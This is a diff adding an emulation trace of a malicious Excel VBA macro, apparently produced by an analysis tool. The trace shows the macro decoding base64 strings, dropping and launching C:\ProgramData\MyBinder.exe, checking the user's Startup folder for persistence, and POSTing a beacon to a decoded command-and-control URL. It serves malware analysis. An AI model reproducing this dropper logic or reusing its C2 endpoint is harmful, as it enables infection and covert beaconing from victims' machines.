@@ -1,0 +1,80 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , EmulationFlow     , VBA source flow: exact; entrypoint: Workbook_Open
+VBA:ThisWorkbook.cls:20::workbook_open           , PartialEvaluation , Sheet1.Activate()
+VBA:Module1.bas:146::DecodeBase64                , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:Module1.bas:146::DecodeBase64                , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:Module1.bas:149::DecodeBase64                , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:Module1.bas:149::DecodeBase64                , FullEvaluation    , With Object(ADODB.Stream)
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Open()
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Write("UXpwY1YybHVaRzkzYzF4TmFXTnliM052Wm5RdVRrVlVYRVp5WVcxbGQyOXlhMXgyTkM0d0xqTXdNekU1")
+VBA:Module1.bas:152::DecodeBase64                , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:Module1.bas:146::DecodeBase64                , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:Module1.bas:146::DecodeBase64                , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:Module1.bas:149::DecodeBase64                , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:Module1.bas:149::DecodeBase64                , FullEvaluation    , With Object(ADODB.Stream)
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Open()
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Write("QzpcV2luZG93c1xNaWNyb3NvZnQuTkVUXEZyYW1ld29ya1x2NC4wLjMwMzE5")
+VBA:Module1.bas:152::DecodeBase64                , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:Module1.bas:146::DecodeBase64                , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:Module1.bas:146::DecodeBase64                , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:Module1.bas:149::DecodeBase64                , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:Module1.bas:149::DecodeBase64                , FullEvaluation    , With Object(ADODB.Stream)
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Open()
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Write("C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319")
+VBA:Module1.bas:152::DecodeBase64                , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:Module1.bas:19::RoutineWork                  , PartialEvaluation , Dir("C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319", vbDirectory)
+VBA:Module1.bas:19::RoutineWork                  , PartialEvaluation , IF Dir(resolves3, vbDirectory) = "" -> Dir(resolves3, vbDirectory) = ""
+VBA:Module1.bas:141::UName                       , EnvEmulation      , Environ("USERNAME") -> "Public"
+VBA:Module1.bas:33::RoutineWork                  , DocumentData      , Range("A124") -> "76,0,0,0,1,20,2,0,0,0,0,0,192,0,0,0,0,0,0,70,155,0,8,0,32,32,0,0,143,133,42,245,214,93,215,1,236,46,19,249,214,93,215,1,243,1,169,251,194,92,215,1,0,86,0,0,0,0,0,0,1,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,245,0,20,0,31,80,224,79,208,32,234,58,105,16,162,216,8,0,43,48,48,157,25,0,47,67,58,92,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,96,0,49,0,0,0,0,0,202,82,189,62,18,32,80,82,79,71,82,65,126,51,0,0,72,0,9,0,4,0,239,190,135,79,219,73,202,82,245,70,46,0,0,0,186,5,0,0,0,0,1,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,149,69,142,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,0,0,24,0,102,0,50,0,0,86,0,0,201,82,136,0,32,32,77,121,66,105,110,100,101,114,46,101,120,101,0,0,74,0,9,0,4,0,239,190,202,82,119,71,202,82,119,71,46,0,0,0,97,44,17,0,0,0,4,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,13,62,209,0,77,0,121,0,66,0,105,0,110,0,100,0,101,0,114,0,46,0,101,0,120,0,101,0,0,0,28,0,0,0,74,0,0,0,28,0,0,0,1,0,0,0,28,0,0,0,45,0,0,0,0,0,0,0,73,0,0,0,17,0,0,0,3,0,0,0,206,0,198,188,16,0,0,0,0,67,58,92,80,114,111,103,114,97,109,68,97,116,97,92,77,121,66,105,110,100,101,114,46,101,120,101,0,0,33,0,46,0,46,0,92,0,46,0,46,0,92,0,46,0,46,0,92,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,92,0,77,0,121,0,66,0,105,0,110,0,100,0,101,0,114,0,46,0,101,0,120,0,101,0,14,0,67,0,58,0,92,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,96,0,0,0,3,0,0,160,88,0,0,0,0,0,0,0,100,101,115,107,116,111,112,45,106,52,117,57,105,50,98,0,72,43,97,194,45,145,160,70,161,20,124,63,105,133,118,45,62,73,159,142,251,200,235,17,146,50,0,80,86,192,0,8,72,43,97,194,45,145,160,70,161,20,124,63,105,133,118,45,62,73,159,142,251,200,235,17,146,50,0,80,86,192,0,8,172,1,0,0,9,0,0,160,81,0,0,0,49,83,80,83,237,48,189,218,67,0,137,71,167,248,208,19,164,115,102,34,53,0,0,0,100,0,0,0,0,31,0,0,0,17,0,0,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,32,0,40,0,67,0,58,0,41,0,0,0,0,0,0,0,0,0,177,0,0,0,49,83,80,83,48,241,37,183,239,71,26,16,165,241,2,96,140,158,235,172,45,0,0,0,10,0,0,0,0,31,0,0,0,13,0,0,0,77,0,121,0,66,0,105,0,110,0,100,0,101,0,114,0,46,0,101,0,120,0,101,0,0,0,0,0,21,0,0,0,15,0,0,0,0,64,0,0,0,0,237,220,245,214,93,215,1,21,0,0,0,12,0,0,0,0,21,0,0,0,0,86,0,0,0,0,0,0,41,0,0,0,4,0,0,0,0,31,0,0,0,12,0,0,0,65,0,112,0,112,0,108,0,105,0,99,0,97,0,116,0,105,0,111,0,110,0,0,0,21,0,0,0,14,0,0,0,0,64,0,0,0,243,1,169,251,194,92,215,1,0,0,0,0,101,0,0,0,49,83,80,83,166,106,99,40,61,149,210,17,181,214,0,192,79,217,24,208,73,0,0,0,30,0,0,0,0,31,0,0,0,28,0,0,0,67,0,58,0,92,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,92,0,77,0,121,0,66,0,105,0,110,0,100,0,101,0,114,0,46,0,101,0,120,0,101,0,0,0,0,0,0,0,57,0,0,0,49,83,80,83,177,22,109,68,173,141,112,72,167,72,64,46,164,61,120,140,29,0,0,0,104,0,0,0,0,72,0,0,0,192,26,206,143,0,0,0,0,0,0,80,31,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0"
+VBA:Module1.bas:41::RoutineWork                  , PartialEvaluation , Sheets("Sheet1").Range("A183:A185")
+VBA:Module1.bas:43::RoutineWork                  , PartialEvaluation , FOR Each cl in Sheets("Sheet1").Range("A183:A185")
+VBA:Module1.bas:146::DecodeBase64                , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:Module1.bas:146::DecodeBase64                , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:Module1.bas:149::DecodeBase64                , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:Module1.bas:149::DecodeBase64                , FullEvaluation    , With Object(ADODB.Stream)
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Open()
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Write("TG1WNFpRPT0=")
+VBA:Module1.bas:152::DecodeBase64                , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:Module1.bas:146::DecodeBase64                , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:Module1.bas:146::DecodeBase64                , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:Module1.bas:149::DecodeBase64                , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:Module1.bas:149::DecodeBase64                , FullEvaluation    , With Object(ADODB.Stream)
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Open()
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Write("LmV4ZQ==")
+VBA:Module1.bas:152::DecodeBase64                , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:Module1.bas:146::DecodeBase64                , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:Module1.bas:146::DecodeBase64                , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:Module1.bas:148::DecodeBase64                , StringValue       , b -> ".exe"
+VBA:Module1.bas:149::DecodeBase64                , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:Module1.bas:149::DecodeBase64                , FullEvaluation    , With Object(ADODB.Stream)
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Open()
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Write(".exe")
+VBA:Module1.bas:151::DecodeBase64                , StringValue       , DecodeBase64 -> ".exe"
+VBA:Module1.bas:152::DecodeBase64                , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:Module1.bas:80::RoutineWork                  , StringValue       , dimms5 -> ".exe"
+VBA:Module1.bas:87::RoutineWork                  , StringValue       , daemon_name -> "c:\\programdata\\MyBinder.exe"
+VBA:Module1.bas:107::distributor                 , PartialEvaluation , Dir("c:\\programdata\\MyBinder.exe")
+VBA:Module1.bas:107::distributor                 , PartialEvaluation , IF Len(Dir(daemon_name)) = 0 -> Len(Dir(daemon_name)) = 0
+VBA:Module1.bas:107::distributor                 , PartialEvaluation , Dir("C:\\Users\\Public" & "\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\" + naming + StrConv(sion, vbUnicode))
+VBA:Module1.bas:107::distributor                 , PartialEvaluation , IF Len(Dir(daemon_name)) = 0 -> Len(Dir(daemon_name)) = 0
+VBA:Module1.bas:95::RoutineWork                  , HostAction        , Shell("c:\\programdata\\MyBinder.exe")
+VBA:Module1.bas:97::RoutineWork                  , PartialEvaluation , Join(Array("symetric=Public", "unsyms=macros", "polls=96"), "&")
+VBA:Module1.bas:99::RoutineWork                  , DocumentData      , Range("A100") -> "aHR0cDovL2l3ZXN0Y2xvdWQuY29tL1BpY2tAV2hhdHNvZXZlci9NYWMucGhw"
+VBA:Module1.bas:146::DecodeBase64                , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:Module1.bas:146::DecodeBase64                , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:Module1.bas:148::DecodeBase64                , StringValue       , b -> "http://iwestcloud.com/Pick@Whatsoever/Mac.php"
+VBA:Module1.bas:149::DecodeBase64                , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:Module1.bas:149::DecodeBase64                , FullEvaluation    , With Object(ADODB.Stream)
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Open()
+VBA:Module1.bas:150::DecodeBase64                , HostAction        , Object(ADODB.Stream).Write("http://iwestcloud.com/Pick@Whatsoever/Mac.php")
+VBA:Module1.bas:151::DecodeBase64                , StringValue       , DecodeBase64 -> "http://iwestcloud.com/Pick@Whatsoever/Mac.php"
+VBA:Module1.bas:152::DecodeBase64                , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:Module1.bas:99::RoutineWork                  , StringValue       , var5 -> "http://iwestcloud.com/Pick@Whatsoever/Mac.php"
+VBA:Module1.bas:123::betterleave                 , EnvEmulation      , CreateObject("MSXML2.ServerXMLHTTP")
+VBA:Module1.bas:124::betterleave                 , StringValue       , URL -> "http://iwestcloud.com/Pick@Whatsoever/Mac.php"
+VBA:Module1.bas:125::betterleave                 , HostAction        , Object(MSXML2.ServerXMLHTTP).Open("POST", "http://iwestcloud.com/Pick@Whatsoever/Mac.php", false)
+VBA:Module1.bas:127::betterleave                 , HostAction        , Object(MSXML2.ServerXMLHTTP).setRequestHeader("Content-type", "application/x-www-form-urlencoded")
+VBA:Module1.bas:129::betterleave                 , HostAction        , Object(MSXML2.ServerXMLHTTP).send(Join(Array("symetric=Public", "unsyms=macros", "polls=96"), "&"))
+VBA:Module1.bas:133::betterleave                 , StringValue       , betterleave -> "HTTP MSXML2.ServerXMLHTTP.Status MSXML2.ServerXMLHTTP.StatusText"
+VBA:Module1.bas:100::RoutineWork                 , StringValue       , str_ -> "HTTP MSXML2.ServerXMLHTTP.Status MSXML2.ServerXMLHTTP.StatusText"
+VBA:ThisWorkbook.cls:22::workbook_open           , PartialEvaluation , Sheet4.Copy()
